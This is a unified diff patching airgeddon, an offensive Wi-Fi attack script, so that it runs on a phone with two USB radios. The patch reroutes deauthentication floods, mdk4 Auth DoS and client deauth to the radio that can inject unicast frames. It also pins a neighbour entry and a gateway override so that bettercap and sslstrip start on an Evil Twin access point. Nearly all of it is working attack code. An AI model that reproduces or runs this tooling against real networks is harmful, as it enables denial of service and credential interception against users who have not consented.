@@ -1,0 +1,352 @@
+--- a/airgeddon.sh
++++ b/airgeddon.sh
+@@ -1691,6 +1691,19 @@
+ 
+ 	disable_rfkill
+ 
++	# airgeddon-phone-patch: use the secondary radio's own monitor interface
++	# for deauthentication when one is available. Some drivers (rtl88x2bu)
++	# stop injecting as soon as a second monitor VIF is created on their phy,
++	# and the secondary radio is already in monitor mode for the attack.
++	et_deauth_uses_secondary=0
++	if [ -n "${secondary_wifi_interface}" ] && [ "${secondary_wifi_interface}" != "${interface}" ] && [ -d "/sys/class/net/${secondary_wifi_interface}" ]; then
++		iface_monitor_et_deauth="${secondary_wifi_interface}"
++		et_deauth_uses_secondary=1
++		ip link set "${iface_monitor_et_deauth}" up > /dev/null 2>&1
++		iw dev "${iface_monitor_et_deauth}" set channel "${channel}" > /dev/null 2>&1
++		return 0
++	fi
++
+ 	iface_phy_number=${phy_interface:3:1}
+ 	iface_monitor_et_deauth="mon${iface_phy_number}"
+ 
+@@ -1749,9 +1762,22 @@
+ 
+ 	mac_spoofing_desired=0
+ 
+-	iw dev "${iface_monitor_et_deauth}" del > /dev/null 2>&1
++	# airgeddon-phone-patch: never delete the secondary radio's own interface
++	if [ "${et_deauth_uses_secondary}" = "1" ]; then
++		ip link set "${iface_monitor_et_deauth}" down > /dev/null 2>&1
++		# It is a real adapter, not a VIF: put it back to managed and hand it to
++		# NetworkManager so the panel icon works again after the attack.
++		iw dev "${iface_monitor_et_deauth}" set type managed > /dev/null 2>&1
++		ip link set "${iface_monitor_et_deauth}" up > /dev/null 2>&1
++		nmcli dev set "${iface_monitor_et_deauth}" managed yes > /dev/null 2>&1
++	else
++		iw dev "${iface_monitor_et_deauth}" del > /dev/null 2>&1
++	fi
+ 
+ 	ip addr del "${et_ip_router}/${std_c_mask}" dev "${interface}" > /dev/null 2>&1
++	# airgeddon-phone-patch: drop the static neighbour entry that was pinned so
++	# bettercap could resolve the AP gateway (see launch_bettercap_sniffing).
++	ip neigh del "${et_ip_router}" dev "${interface}" > /dev/null 2>&1
+ 	ip route del "${et_ip_range}/${std_c_mask_cidr}" dev "${interface}" table local proto static scope link > /dev/null 2>&1
+ 
+ 	if [ "${et_initial_state}" = "Managed" ]; then
+@@ -2104,6 +2130,139 @@
+ 	exit_script_option
+ }
+ 
++# airgeddon-phone-patch: read the kernel driver name behind an interface
++function iface_driver_name() {
++
++	debug_print
++
++	ethtool -i "${1}" 2> /dev/null | awk -F': ' '/^driver:/{print $2; exit}'
++}
++
++# airgeddon-phone-patch: is this interface handled by the rtl88x2bu driver?
++function iface_is_dwa185() {
++
++	debug_print
++
++	local driver
++	driver=$(iface_driver_name "${1}")
++	[[ "${driver}" =~ ^(88x2bu|rtl88x2bu|rtl8812bu)$ ]]
++}
++
++# airgeddon-phone-patch: find another connected radio handled by a driver
++function find_iface_by_driver() {
++
++	debug_print
++
++	local iface
++	for iface in $(iw dev 2> /dev/null | awk '/Interface/{print $2}'); do
++		[ "${iface}" = "${interface}" ] && continue
++		if [ "$(iface_driver_name "${iface}")" = "${1}" ]; then
++			echo "${iface}"
++			return 0
++		fi
++	done
++	return 1
++}
++
++# airgeddon-phone-patch: mdk4 Auth DoS and client-targeted deauth send unicast
++# management frames. The rtl88x2bu driver drops those in monitor mode (broadcast
++# TX works), so the MT7601U radio has to send them. The MT7601U is 2.4 GHz only.
++function switch_to_mt7601u_for_unicast_dos() {
++
++	debug_print
++
++	if [ -n "${channel}" ] && [ "${channel}" -gt 14 ] 2> /dev/null; then
++		echo
++		echo -e "${yellow_color}[i] This attack needs unicast management TX. The DWA-185 driver drops those frames; the MT7601U (2.4 GHz only) can send them.${normal_color}"
++		echo -e "${yellow_color}[i] Use a 2.4 GHz target with the MT7601U for this attack.${normal_color}"
++		language_strings "${language}" 115 "read"
++		return 1
++	fi
++
++	if ! iface_is_dwa185 "${interface}"; then
++		return 0
++	fi
++
++	local mt_iface
++	if ! mt_iface=$(find_iface_by_driver "mt7601u"); then
++		echo
++		echo -e "${yellow_color}[i] This attack needs unicast management TX.${normal_color}"
++		echo -e "${yellow_color}[i] The DWA-185 driver drops those frames in monitor mode; connect the MT7601U to run it.${normal_color}"
++		language_strings "${language}" 115 "read"
++		return 0
++	fi
++
++	echo
++	echo -e "${yellow_color}[i] Unicast management TX needed: using ${white_color}${mt_iface}${yellow_color} instead of ${white_color}${interface}${yellow_color} for this attack.${normal_color}"
++	language_strings "${language}" 115 "read"
++
++	interface="${mt_iface}"
++	phy_interface=$(physical_interface_finder "${interface}")
++	check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
++	current_iface_on_messages="${interface}"
++
++	if ! check_monitor_enabled "${interface}"; then
++		if ! monitor_option "${interface}"; then
++			return 1
++		fi
++	fi
++	ifacemode="Monitor"
++	iw dev "${interface}" set channel "${channel}" > /dev/null 2>&1
++
++	return 0
++}
++
++# airgeddon-phone-patch: Auth DoS inside Evil Twin needs unicast management TX
++# from the DoS radio, so the fake AP runs on the DWA-185 (hostapd works there,
++# 2.4 + 5 GHz) and the MT7601U sends the Auth DoS frames.
++function et_authdos_role_swap() {
++
++	debug_print
++
++	[ "${et_dos_attack}" = "Auth DoS" ] || return 0
++	[ -n "${secondary_wifi_interface}" ] || return 0
++	[ "${secondary_wifi_interface}" = "${interface}" ] && return 0
++
++	local primary_driver secondary_driver
++	primary_driver=$(iface_driver_name "${interface}")
++	secondary_driver=$(iface_driver_name "${secondary_wifi_interface}")
++
++	# already the right way round
++	if iface_is_dwa185 "${interface}" && [ "${secondary_driver}" = "mt7601u" ]; then
++		return 0
++	fi
++
++	# only swap a DWA-185 + MT7601U pair
++	if [ "${primary_driver}" != "mt7601u" ] || ! iface_is_dwa185 "${secondary_wifi_interface}"; then
++		echo
++		echo -e "${yellow_color}[i] Auth DoS needs unicast management TX from the DoS radio.${normal_color}"
++		echo -e "${yellow_color}[i] Select the MT7601U as secondary interface for Auth DoS.${normal_color}"
++		return 0
++	fi
++
++	local old_primary="${interface}"
++	local old_primary_phy="${phy_interface}"
++
++	interface="${secondary_wifi_interface}"
++	phy_interface="${secondary_phy_interface}"
++	secondary_wifi_interface="${old_primary}"
++	secondary_phy_interface="${old_primary_phy}"
++	current_iface_on_messages="${interface}"
++
++	check_interface_supported_bands "${phy_interface}" "main_wifi_interface"
++	check_interface_supported_bands "${secondary_phy_interface}" "secondary_wifi_interface"
++
++	case "$(iw dev "${interface}" info 2> /dev/null | awk '/type/{print $2; exit}')" in
++		"managed") ifacemode="Managed" ;;
++		"monitor") ifacemode="Monitor" ;;
++	esac
++
++	echo
++	echo -e "${yellow_color}[i] Auth DoS: ${white_color}${interface}${yellow_color} runs the fake AP, ${white_color}${secondary_wifi_interface}${yellow_color} sends the Auth DoS frames.${normal_color}"
++
++	return 0
++}
++
+ #WPA3 attacks menu
+ function hookable_wpa3_attacks_menu() {
+ 
+@@ -3073,6 +3232,8 @@
+ 				set_target_band_id_from_channel
+ 			fi
+ 
++			et_authdos_role_swap
++
+ 			if [[ "${dos_pursuit_mode}" -eq 1 && ( ("${target_band_id}" = "${band_6ghz}" && "${interfaces_band_info['secondary_wifi_interface','6Ghz_allowed']}" -eq 0) || ("${target_band_id}" = "${band_5ghz}" && "${interfaces_band_info['secondary_wifi_interface','5Ghz_allowed']}" -eq 0) ) ]]; then
+ 				echo
+ 				language_strings "${language}" 394 "red"
+@@ -3174,10 +3335,13 @@
+ 	if [[ "${1}" = "dos_pursuit_mode" ]] || [[ "${1}" = "secondary_interface" ]]; then
+ 		readarray -t secondary_ifaces < <(iw dev | grep "Interface" | awk '{print $2}' | grep "${interface}" -v)
+ 	elif [ "${1}" = "internet" ]; then
++		# airgeddon-phone-patch: 'ip link' prints stacked interfaces as
++		# name@parent (e.g. rmnet_data2@rmnet_ipa0). The kernel name is the
++		# part before '@'; keep it so route checks and iptables work.
+ 		if [ -n "${secondary_wifi_interface}" ]; then
+-			readarray -t secondary_ifaces < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | grep -E "^lo$" -v | grep "${interface}" -v | grep "${secondary_wifi_interface}" -v)
++			readarray -t secondary_ifaces < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | sed 's/@.*//' | grep -E "^lo$" -v | grep "${interface}" -v | grep "${secondary_wifi_interface}" -v)
+ 		else
+-			readarray -t secondary_ifaces < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | grep -E "^lo$" -v | grep "${interface}" -v)
++			readarray -t secondary_ifaces < <(ip link | grep -E "^[0-9]+" | cut -d ':' -f 2 | awk '{print $1}' | sed 's/@.*//' | grep -E "^lo$" -v | grep "${interface}" -v)
+ 		fi
+ 	fi
+ 
+@@ -5609,9 +5773,16 @@
+ 	fi
+ 
+ 	sleep "${dos_delay}"
+-	airodump-ng -w "${tmpdir}dos_pm" "${interface_pursuit_mode_scan}" --band "${airodump_band_modifier}" > /dev/null 2>&1 &
+-	dos_pursuit_mode_scan_pid=$!
+-	dos_pursuit_mode_pids+=("${dos_pursuit_mode_scan_pid}")
++	# airgeddon-phone-patch: when the secondary radio is also the deauth
++	# interface, skip the pursuit scan. Running airodump-ng on the same
++	# interface as the deauthentication breaks the attack.
++	if [ "${interface_pursuit_mode_scan}" = "${interface_pursuit_mode_deauth}" ]; then
++		dos_pursuit_mode_scan_pid=""
++	else
++		airodump-ng -w "${tmpdir}dos_pm" "${interface_pursuit_mode_scan}" --band "${airodump_band_modifier}" > /dev/null 2>&1 &
++		dos_pursuit_mode_scan_pid=$!
++		dos_pursuit_mode_pids+=("${dos_pursuit_mode_scan_pid}")
++	fi
+ 
+ 	if [[ -n "${2}" ]] && [[ "${2}" = "relaunch" ]]; then
+ 		if [[ -n "${enterprise_mode}" ]] || [[ -n "${et_mode}" ]]; then
+@@ -5886,6 +6057,11 @@
+ 		return
+ 	fi
+ 
++	# airgeddon-phone-patch: mdk4 client deauth is unicast; use the MT7601U
++	if ! switch_to_mt7601u_for_unicast_dos; then
++		return
++	fi
++
+ 	if ! check_target_band_supported_by_interface "main_wifi_interface"; then
+ 		return
+ 	fi
+@@ -6224,6 +6400,11 @@
+ 		return
+ 	fi
+ 
++	# airgeddon-phone-patch: Auth DoS is unicast; use the MT7601U
++	if ! switch_to_mt7601u_for_unicast_dos; then
++		return
++	fi
++
+ 	if ! check_6ghz_thirdparty_tools_compatibility; then
+ 		return
+ 	fi
+@@ -12673,6 +12854,7 @@
+ 		et_initial_state="${et_initial_state}"
+ 		interface_airmon_compatible=${interface_airmon_compatible}
+ 		iface_monitor_et_deauth="${iface_monitor_et_deauth}"
++		et_deauth_uses_secondary="${et_deauth_uses_secondary}"
+ 		airmon="${airmon}"
+ 		enterprise_returning_vars_file="${tmpdir}${enterprisedir}returning_vars.txt"
+ 		enterprise_heredoc_mode="${enterprise_mode}"
+@@ -12691,7 +12873,11 @@
+ 				rfkill unblock all > /dev/null 2>&1
+ 			fi
+ 
+-			iw dev "\${iface_monitor_et_deauth}" del > /dev/null 2>&1
++			if [ "\${et_deauth_uses_secondary}" = "1" ]; then
++				ip link set "\${iface_monitor_et_deauth}" down > /dev/null 2>&1
++			else
++				iw dev "\${iface_monitor_et_deauth}" del > /dev/null 2>&1
++			fi
+ 
+ 			if [ "\${et_initial_state}" = "Managed" ]; then
+ 				ip link set "\${interface}" down > /dev/null 2>&1
+@@ -13995,7 +14181,18 @@
+ 	if compare_floats_greater_or_equal "${bettercap_version}" "${bettercap2_version}"; then
+ 		set_bettercap_config
+ 
+-		bettercap_cmd="bettercap -iface ${interface} -no-history -caplet ${tmpdir}${bettercap_config_file}"
++		# airgeddon-phone-patch: bettercap's http.proxy refuses to start unless it
++		# can resolve a gateway (ip + MAC) for the sniffing interface. On a normal
++		# PC there is a default route so this is free; here the AP interface is a
++		# standalone subnet with no gateway at all, so bettercap aborts the caplet
++		# with "[err] error while running caplet: Exit status 1" and sslstrip never
++		# comes up. Two fixes:
++		#   1. pin a static neighbour entry for our own AP address, so the gateway
++		#      MAC lookup succeeds (bettercap reads /proc/net/arp),
++		#   2. pass -gateway-override with the AP router IP.
++		ip neigh replace "${et_ip_router}" lladdr "$(cat "/sys/class/net/${interface}/address" 2> /dev/null)" dev "${interface}" > /dev/null 2>&1
++
++		bettercap_cmd="bettercap -iface ${interface} -no-history -gateway-override ${et_ip_router} -caplet ${tmpdir}${bettercap_config_file}"
+ 
+ 		if [ "${bettercap_log}" -eq 1 ]; then
+ 			bettercap_cmd+=" | tee ${tmp_bettercaplog}"
+@@ -14537,37 +14734,46 @@
+ 	ask_timeout "capture_handshake_decloak"
+ 	capture_handshake_window
+ 
++	# airgeddon-phone-patch: capture on the primary interface but send the
++	# deauthentication from the secondary radio when one is available. With a
++	# single radio the same interface has to do both, which breaks injection on
++	# drivers that refuse to inject while a monitor VIF exists.
++	handshake_deauth_iface="${interface}"
++	if [ -n "${secondary_wifi_interface}" ] && [ "${secondary_wifi_interface}" != "${interface}" ] && [ -e "/sys/class/net/${secondary_wifi_interface}" ]; then
++		handshake_deauth_iface="${secondary_wifi_interface}"
++	fi
++
+ 	case ${et_dos_attack} in
+ 		"${mdk_command}")
+ 			rm -rf "${tmpdir}bl.txt" > /dev/null 2>&1
+ 			echo "${bssid}" > "${tmpdir}bl.txt"
+-			iw dev "${interface}" set channel "${channel}" > /dev/null 2>&1
++			iw dev "${handshake_deauth_iface}" set channel "${channel}" > /dev/null 2>&1
+ 			recalculate_windows_sizes
+-			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"${mdk_command} amok attack\"" "${mdk_command} ${interface} d -b ${tmpdir}bl.txt -c ${channel}" "${mdk_command} amok attack"
++			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"${mdk_command} amok attack\"" "${mdk_command} ${handshake_deauth_iface} d -b ${tmpdir}bl.txt -c ${channel}" "${mdk_command} amok attack"
+ 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
+-				get_tmux_process_id "${mdk_command} ${interface} d -b ${tmpdir}bl.txt -c ${channel}"
++				get_tmux_process_id "${mdk_command} ${handshake_deauth_iface} d -b ${tmpdir}bl.txt -c ${channel}"
+ 				processidattack="${global_process_pid}"
+ 				global_process_pid=""
+ 			fi
+ 			sleeptimeattack=12
+ 		;;
+ 		"Aireplay")
+-			iw dev "${interface}" set channel "${channel}" > /dev/null 2>&1
++			iw dev "${handshake_deauth_iface}" set channel "${channel}" > /dev/null 2>&1
+ 			recalculate_windows_sizes
+-			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"aireplay deauth attack\"" "aireplay-ng --deauth 0 -a ${bssid} --ignore-negative-one ${interface}" "aireplay deauth attack"
++			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"aireplay deauth attack\"" "aireplay-ng --deauth 0 -a ${bssid} --ignore-negative-one ${handshake_deauth_iface}" "aireplay deauth attack"
+ 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
+-				get_tmux_process_id "aireplay-ng --deauth 0 -a ${bssid} --ignore-negative-one ${interface}"
++				get_tmux_process_id "aireplay-ng --deauth 0 -a ${bssid} --ignore-negative-one ${handshake_deauth_iface}"
+ 				processidattack="${global_process_pid}"
+ 				global_process_pid=""
+ 			fi
+ 			sleeptimeattack=12
+ 		;;
+ 		"Auth DoS")
+-			iw dev "${interface}" set channel "${channel}" > /dev/null 2>&1
++			iw dev "${handshake_deauth_iface}" set channel "${channel}" > /dev/null 2>&1
+ 			recalculate_windows_sizes
+-			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"auth dos attack\"" "${mdk_command} ${interface} a -a ${bssid} -m" "auth dos attack"
++			manage_output "+j -bg \"#000000\" -fg \"#FF0000\" -geometry ${g1_bottomleft_window} -T \"auth dos attack\"" "${mdk_command} ${handshake_deauth_iface} a -a ${bssid} -m" "auth dos attack"
+ 			if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
+-				get_tmux_process_id "${mdk_command} ${interface} a -a ${bssid} -m"
++				get_tmux_process_id "${mdk_command} ${handshake_deauth_iface} a -a ${bssid} -m"
+ 				processidattack="${global_process_pid}"
+ 				global_process_pid=""
+ 			fi
